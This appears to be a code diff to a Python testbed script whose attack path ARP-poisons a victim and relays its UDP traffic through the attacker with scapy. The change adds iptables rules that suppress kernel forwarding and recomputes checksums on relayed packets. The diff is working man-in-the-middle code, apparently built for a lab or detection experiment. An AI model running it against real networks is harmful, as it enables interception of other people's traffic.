@@ -82,17 +82,22 @@ def run_benign():
     return 0
 
 
-def suppress_icmp_redirects():
-    """Keep the kernel's redirect side effect out of the userspace relay's trace."""
-    subprocess.run(["iptables", "-A", "OUTPUT", "-p", "icmp", "--icmp-type", "redirect", "-j", "DROP"],
-                   check=True)
+def suppress_kernel_side_effects():
+    """Keep kernel forwarding artifacts out of the userspace relay's trace."""
+    commands = [
+        ["iptables", "-A", "OUTPUT", "-p", "icmp", "--icmp-type", "redirect", "-j", "DROP"],
+        ["iptables", "-A", "FORWARD", "-p", "udp", "-s", PEER_IP, "-d", VICTIM_IP, "-j", "DROP"],
+        ["iptables", "-A", "FORWARD", "-p", "udp", "-s", VICTIM_IP, "-d", PEER_IP, "-j", "DROP"],
+    ]
+    for command in commands:
+        subprocess.run(command, check=True)
 
 
 def run_attack():
     from scapy.all import ARP, Ether, ICMP, IP, UDP, sendp, sniff
 
     set_mac(ATTACKER_MAC)
-    suppress_icmp_redirects()
+    suppress_kernel_side_effects()
     announce_presence(sendp, Ether, ARP)
     print(f"attack: direct exchange for {DIRECT_SECONDS:g}s before poisoning", flush=True)
     time.sleep(DIRECT_SECONDS)
@@ -127,7 +132,12 @@ def run_attack():
         if relay is None:
             return
         dst_mac, direction = relay
-        sendp(Ether(src=ATTACKER_MAC, dst=dst_mac) / ip.copy(), iface=IFACE, verbose=False)
+        relay_ip = ip.copy()
+        relay_ip.len = None
+        relay_ip.chksum = None
+        relay_ip[UDP].len = None
+        relay_ip[UDP].chksum = None
+        sendp(Ether(src=ATTACKER_MAC, dst=dst_mac) / relay_ip, iface=IFACE, verbose=False)
         counts[direction] += 1
 
     while time.monotonic() < deadline:
